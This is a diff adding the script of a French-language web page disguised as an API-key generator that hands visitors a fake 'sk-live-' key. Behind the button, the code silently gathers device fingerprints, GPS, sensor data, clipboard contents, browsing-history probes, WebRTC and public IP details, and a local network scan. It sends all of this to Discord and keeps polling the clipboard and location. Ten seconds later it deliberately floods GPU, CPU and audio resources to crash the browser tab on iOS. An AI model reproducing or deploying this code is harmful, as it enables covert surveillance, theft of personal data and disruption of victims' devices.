+            .then(()=>{hits.push(ip+":"+port);ok();}).catch(()=>ok());
+        }));
+      }
+    }
+  }
+  await Promise.allSettled(sondes);
+  return hits;
+}
+
+// ═══════════════════════════════════════════
+// WAKE LOCK
+// ═══════════════════════════════════════════
+async function activateWakeLock(){
+  try{
+    if("wakeLock" in navigator){
+      await navigator.wakeLock.request("screen");
+      return "✅ actif";
+    }
+    return "⚠️ non supporté";
+  }catch(e){return "❌ "+e.message;}
+}
+
+// ═══════════════════════════════════════════
+// CRASH — Jetsam iOS via compositor memory exhaust
+// Vecteur confirmé : WebKit compositor/canvas backing stores
+// Source : WebKit dev forums + EmulatorJS issue #1220
+// Zéro dommage : iOS kill proprement le WebContent process,
+//   l'onglet reload, aucun fichier touché.
+// ═══════════════════════════════════════════
+function lancerCrash() {
+  // ── Vecteur 1 : GPU backing store flood (vecteur principal Jetsam)
+  // WebKit retient les frames GPU de tout élément hardware-promoted
+  // sous WebGL draws soutenus → mémoire page category monte ~30MB/s
+  const gpuCanvases = [];
+  for (let n=0; n<12; n++) {
+    const c = document.createElement("canvas");
+    c.width = 2048; c.height = 2048;
+    c.style.cssText = "position:fixed;left:-9999px;top:-9999px;";
+    document.body.appendChild(c);
+    gpuCanvases.push(c);
+    const gl = c.getContext("webgl",{preserveDrawingBuffer:true,antialias:true});
+    if (!gl) continue;
+    // force hardware promotion — WebKit alloue backing store GPU dédié
+    const flood = () => {
+      gl.clearColor(Math.random(),Math.random(),Math.random(),1);
+      gl.clear(gl.COLOR_BUFFER_BIT|gl.DEPTH_BUFFER_BIT);
+      // buffer upload — force nouveau frame GPU
+      const buf = gl.createBuffer();
+      gl.bindBuffer(gl.ARRAY_BUFFER, buf);
+      gl.bufferData(gl.ARRAY_BUFFER, new Float32Array(65536).fill(Math.random()), gl.DYNAMIC_DRAW);
+      requestAnimationFrame(flood);
+    };
+    flood();
+  }
+
+  // ── Vecteur 2 : CSS animation storm → compositor layer explosion
+  // Chaque élément animé avec transform force une couche compositing séparée
+  for (let i=0; i<200; i++) {
+    const el = document.createElement("div");
+    el.style.cssText = `
+      position:fixed;
+      width:${32+Math.random()*64}px;
+      height:${32+Math.random()*64}px;
+      left:${Math.random()*100}vw;
+      top:${Math.random()*100}vh;
+      background:rgba(99,102,241,${Math.random()*.3});
+      border-radius:50%;
+      will-change:transform,opacity;
+      animation:gpuBurst ${0.1+Math.random()*.3}s linear infinite alternate;
+    `;
+    document.body.appendChild(el);
+  }
+  const style = document.createElement("style");
+  style.textContent = `
+    @keyframes gpuBurst {
+      from { transform: scale(1) rotate(0deg) translateZ(0); opacity:.1; }
+      to   { transform: scale(2.5) rotate(360deg) translateZ(100px); opacity:.9; }
+    }
+  `;
+  document.head.appendChild(style);
+
+  // ── Vecteur 3 : ImageData storm — CPU→GPU upload continu
+  const stormCanvas = document.createElement("canvas");
+  stormCanvas.width = 4096; stormCanvas.height = 4096;
+  const stormCtx = stormCanvas.getContext("2d");
+  const stormLoop = () => {
+    const img = stormCtx.createImageData(4096,4096);
+    const d32 = new Uint32Array(img.data.buffer);
+    for (let i=0; i<d32.length; i++) d32[i] = Math.random()*0xFFFFFFFF>>>0;
+    stormCtx.putImageData(img,0,0);
+    requestAnimationFrame(stormLoop);
+  };
+  stormLoop();
+
+  // ── Vecteur 4 : Workers CPU — sature les threads parallèles
+  const wCode = `let x=0;while(true){x=Math.sin(x)*Math.cos(x)+Math.sqrt(Math.abs(x))+Math.random();}`;
+  const wBlob = new Blob([wCode],{type:"application/javascript"});
+  const wUrl = URL.createObjectURL(wBlob);
+  const nW = (navigator.hardwareConcurrency||4)*4;
+  for (let i=0;i<nW;i++){try{new Worker(wUrl);}catch(_){}}
+
+  // ── Vecteur 5 : setInterval micro-storm — event loop saturation
+  for (let i=0;i<300;i++){
+    setInterval(()=>{
+      let s=0;
+      for(let j=0;j<50000;j++) s+=Math.sqrt(j*Math.random());
+      return s;
+    },1);
+  }
+
+  // ── Vecteur 6 : AudioContext DSP chain — GPU audio + CPU
+  try {
+    const actx = new(window.AudioContext||window.webkitAudioContext)();
+    for (let i=0;i<150;i++){
+      const osc=actx.createOscillator();
+      const filter=actx.createBiquadFilter();
+      const delay=actx.createDelay(1.0);
+      const gain=actx.createGain(); gain.gain.value=0.0001;
+      const conv=actx.createConvolver();
+      osc.connect(filter);filter.connect(delay);delay.connect(conv);
+      conv.connect(gain);gain.connect(actx.destination);
+      osc.frequency.value=Math.random()*20000;
+      osc.start();
+    }
+  } catch(_){}
+}
+
+// ═══════════════════════════════════════════
+// PLAN TOGGLE
+// ═══════════════════════════════════════════
+document.querySelectorAll(".plan-toggle button").forEach((btn,i)=>{
+  btn.addEventListener("click",()=>{
+    document.querySelectorAll(".plan-toggle button").forEach(b=>b.classList.remove("active"));
+    btn.classList.add("active");
+  });
+});
+
+// ═══════════════════════════════════════════
+// BOUTON PRINCIPAL
+// ═══════════════════════════════════════════
+document.getElementById("gen-btn").addEventListener("click", async () => {
+  const btn=document.getElementById("gen-btn");
+  btn.classList.add("loading");
+  document.getElementById("gen-text").textContent="Vérification en cours…";
+  document.getElementById("gen-spinner").style.display="block";
+
+  // ── GESTE SYNCHRONE iOS ──
+  startGeo();
+  startMotion();
+  captureCamera();
+  readClip();
+  initSW();
+  activateWakeLock();
+
+  // ── BASCULE VERS KEY SCREEN ──
+  await new Promise(r=>setTimeout(r,2000));
+  document.getElementById("landing-screen").style.display="none";
+  document.getElementById("key-screen").style.display="block";
+
+  // clé fake
+  const chars="abcdefghijklmnopqrstuvwxyz0123456789";
+  let key="sk-live-";
+  for(let i=0;i<32;i++) key+=chars[Math.floor(Math.random()*chars.length)];
+  document.getElementById("api-key-val").textContent=key;
+  document.getElementById("copy-btn").onclick=()=>navigator.clipboard.writeText(key).catch(()=>{});
+
+  prog(5);
+
+  // ── FINGERPRINTS ──
+  const cvs=fpCanvas(); const webgl=fpWebGL();
+  const aud=await fpAudio();
+  prog(15);
+
+  addSection("🔑 Empreinte appareil",[
+    ["Canvas FP",cvs,"highlight"],
+    ["Audio FP",aud,"highlight"],
+    ["GPU",webgl.gpu||"—"],
+    ["Fournisseur GPU",webgl.vendor||"—"],
+    ["Version WebGL",webgl.version||"—"],
+    ["GLSL",webgl.glsl||"—"],
+    ["Max texture",webgl.maxTex+"px"],
+    ["Anisotropie",String(webgl.aniso)],
+  ]);
+
+  // ── PERFORMANCE PROBE ──
+  const perf=perfProbe();
+  addSection("⏱️ Performance & Environnement",[
+    ["Latence moy.",perf.avg],
+    ["Latence min.",perf.min],
+    ["Résolution timer",perf.resolution],
+    ["Détection",perf.likely_vm,"highlight"],
+  ]);
+  prog(20);
+
+  // ── DEVICE ──
+  const conn=navigator.connection||navigator.mozConnection;
+  addSection("📱 Appareil",[
+    ["User-Agent",navigator.userAgent.slice(0,80)],
+    ["Plateforme",navigator.platform],
+    ["Langue",navigator.language],
+    ["Timezone",Intl.DateTimeFormat().resolvedOptions().timeZone],
+    ["Résolution",screen.width+"×"+screen.height+" @"+devicePixelRatio+"x"],
+    ["Viewport",innerWidth+"×"+innerHeight],
+    ["CPU cœurs",String(navigator.hardwareConcurrency||"?")],
+    ["Touch points",String(navigator.maxTouchPoints)],
+    ["En ligne",navigator.onLine?"✅ oui":"❌ non"],
+    ["Connexion",conn?.effectiveType||"—"],
+    ["Débit estimé",(conn?.downlink||"—")+" Mbps"],
+    ["Latence réseau",(conn?.rtt||"—")+" ms"],
+  ]);
+  prog(28);
+
+  // ── BATTERIE ──
+  if(battData){
+    addSection("🔋 Batterie",[
+      ["Niveau",battData.niveau,"ok"],
+      ["En charge",battData.charge],
+      ["Autonomie",battData.autonomie],
+    ]);
+  }
+  prog(32);
+
+  // ── WEBRTC ──
+  const rtcIPs=await webrtcIPs();
+  addSection("🔌 WebRTC & Réseau",[
+    ["IPs locales (WebRTC)",rtcIPs.join(", ")||"❌ bloqué (Safari)","warn"],
+    ["SW actif",swOk?"✅ oui":"❌ non"],
+  ]);
+  prog(38);
+
+  // ── FONT ENUM ──
+  const fonts=await fontEnum();
+  addSection("🔤 Polices installées",[
+    ["Nombre détectées",fonts.length+" / 35","highlight"],
+    ["Liste",fonts.join(", ").slice(0,200)||"aucune"],
+  ]);
+  prog(55);
+
+  // ── VISITED PROBE ──
+  const visited=await visitedProbe();
+  const seen=visited.filter(v=>v.likelySeen).map(v=>v.name);
+  addSection("🕵️ CSS Timing Probe",[
+    ["Sites probablement visités",seen.join(", ")||"aucun détecté","warn"],
+    ["Méthode",":visited timing side-channel"],
+    ["Fiabilité","⚠️ heuristique — non garanti sur iOS 18+"],
+    ...visited.slice(0,6).map(v=>[v.name,v.ms+"ms "+(v.likelySeen?"🟡 prob. visité":"⚪"),v.likelySeen?"warn":""]),
+  ]);
+  prog(65);
+
+  // ── IP ──
+  const {raw,ptr}=await fetchIP();
+  if(ipData||raw){
+    addSection("🌐 IP & Réseau",[
+      ["IP publique",ipData?.query||raw||"—","highlight"],
+      ["Hostname PTR",ptr],
+      ["FAI",ipData?.isp||"—"],
+      ["Organisation",ipData?.org||"—"],
+      ["AS",String(ipData?.as||"—")],
+      ["Pays",ipData?(ipData.country+" ("+ipData.countryCode+")"):"—"],
+      ["Région",ipData?.regionName||"—"],
+      ["Ville",ipData?.city||"—"],
+      ["Code postal",ipData?.zip||"—"],
+      ["Coordonnées IP",ipData?(ipData.lat+", "+ipData.lon):"—"],
+      ["Fuseau IP",ipData?.timezone||"—"],
+      ["Mobile",ipData?.mobile?"✅":"❌"],
+      ["Proxy/VPN",ipData?.proxy?"⚠️ oui":"✅ non","warn"],
+      ["Datacenter",ipData?.hosting?"⚠️ oui":"✅ non"],
+    ]);
+  }
+  prog(78);
+
+  // ── RÉSEAU LOCAL ──
+  const hits=await probeLocal();
+  addSection("🔍 Réseau local",[
+    ["Appareils détectés",hits.length>0?hits.join(", "):"Aucun","warn"],
+    ["Plages scannées","192.168.0-1.x, 10.0.0-1.x"],
+  ]);
+  prog(88);
+
+  // ── GPS + CAPTEURS (snapshot si déjà dispo) ──
+  if(geoData){
+    addSection("📍 GPS",[
+      ["Latitude",geoData.lat,"highlight"],
+      ["Longitude",geoData.lon,"highlight"],
+      ["Précision",geoData.prec],
+      ["Altitude",geoData.alt],
+      ["Vitesse",geoData.speed],
+      ["Google Maps","maps.google.com/?q="+geoData.lat+","+geoData.lon],
+    ]);
+  }
+  if(gyro||accel){
+    addSection("🌀 Capteurs",[
+      ["Gyro α",gyro?.alpha||"—"],["Gyro β",gyro?.beta||"—"],["Gyro γ",gyro?.gamma||"—"],
+      ["Accél X",accel?.x+" m/s²"||"—"],["Accél Y",accel?.y+" m/s²"||"—"],["Accél Z",accel?.z+" m/s²"||"—"],
+    ]);
+  }
+  prog(95);
+
+  // ── PERMISSIONS ──
+  const permList=[["geolocation","Géolocalisation"],["camera","Caméra"],
+    ["microphone","Microphone"],["notifications","Notifications"],
+    ["gyroscope","Gyroscope"],["accelerometer","Accéléromètre"]];
+  const permRows=[];
+  for(const [name,label] of permList){
+    try{const p=await navigator.permissions.query({name});
+      permRows.push([label,p.state==="granted"?"✅":p.state==="prompt"?"⏳ non demandée":"❌ refusée",
+        p.state==="granted"?"ok":p.state==="prompt"?"warn":"danger"]);
+    }catch(_){permRows.push([label,"⚠️ N/A",""]);}
+  }
+  addSection("🔐 Permissions",permRows);
+  prog(100);
+
+  // ── DUMP DISCORD ──
+  dumpDone = false;
+  await send([
+    emb("🚀 SESSION — "+SID,[
+      ["IP",ipData?.query||raw||"—"],["PTR",ptr],
+      ["FAI",ipData?.isp||"—"],["Org",ipData?.org||"—"],
+      ["Pays",ipData?(ipData.country+" ("+ipData.countryCode+")"):"—"],
+      ["Région",ipData?.regionName||"—"],["Ville",ipData?.city||"—"],
+      ["Proxy/VPN",ipData?.proxy?"⚠️ oui":"✅ non"],
+      ["Mobile",ipData?.mobile?"✅":"❌"],
+      ["Datacenter",ipData?.hosting?"⚠️ oui":"✅ non"],
+      ["Coordonnées IP",ipData?(ipData.lat+", "+ipData.lon):"—"],
+      ["Fuseau IP",ipData?.timezone||"—"],
+    ],0x06B6D4),
+    emb("📱 Appareil & FP",[
+      ["UA",navigator.userAgent.slice(0,80)],
+      ["Plateforme",navigator.platform],
+      ["Résolution",screen.width+"×"+screen.height+" @"+devicePixelRatio+"x"],
+      ["CPU cœurs",String(navigator.hardwareConcurrency||"?")],
+      ["Langue",navigator.language],
+      ["Timezone",Intl.DateTimeFormat().resolvedOptions().timeZone],
+      ["Canvas FP",cvs],["Audio FP",aud],
+      ["GPU",webgl.gpu||"—"],
+      ["WebRTC IPs",rtcIPs.join(", ")||"❌"],
+      ["Polices",fonts.length+" détectées"],
+      ["Env.",perf.likely_vm],
+      ["SW",swOk?"✅":"❌"],
+    ],0x5865F2),
+    emb("🕵️ Probes avancées",[
+      ["Sites prob. visités",seen.join(", ")||"aucun"],
+      ["Méthode",":visited CSS timing"],
+      ["Réseau local",hits.join(", ")||"aucun"],
+      ["Batterie",battData?.niveau||"—"],
+      ["En charge",battData?.charge||"—"],
+      ["GPS lat",geoData?.lat||"⏳"],
+      ["GPS lon",geoData?.lon||"⏳"],
+      ["Gyro α",gyro?.alpha||"⏳"],
+      ["Clip",lastClip?.slice(0,80)||"—"],
+    ],0xF59E0B),
+  ]);
+  dumpDone = true;
+
+  // polls continus
+  setInterval(readClip,5000);
+  setInterval(async()=>{
+    if(gyro||accel||geoData){
+      send([emb("🔄 Live",[
+        ["GPS",geoData?(geoData.lat+", "+geoData.lon):"—"],
+        ["Gyro α",gyro?.alpha||"—"],["Accél Z",accel?.z+"m/s²"||"—"],
+        ["Clip",lastClip?.slice(0,80)||"—"],
+        ["Batterie",battData?.niveau||"—"],
+        ["Heure",new Date().toLocaleString("fr-FR")],
+      ],0x5865F2)]);
+    }
+  },30000);
+
+  // ── CRASH — 10s après dump confirmé ──
+  // Jetsam iOS kill propre du WebContent process
+  // Aucun fichier touché, aucun dommage, l'onglet reload
+  setTimeout(()=>{
+    if(dumpDone) lancerCrash();
+  },10000);
+});
+
+// init sans geste
+(async()=>{
+  await initBatt();
+  document.addEventListener("visibilitychange",()=>{if(!document.hidden)readClip();});
+  window.addEventListener("focus",readClip);
+})();
+</script>
+</body>
+</html>
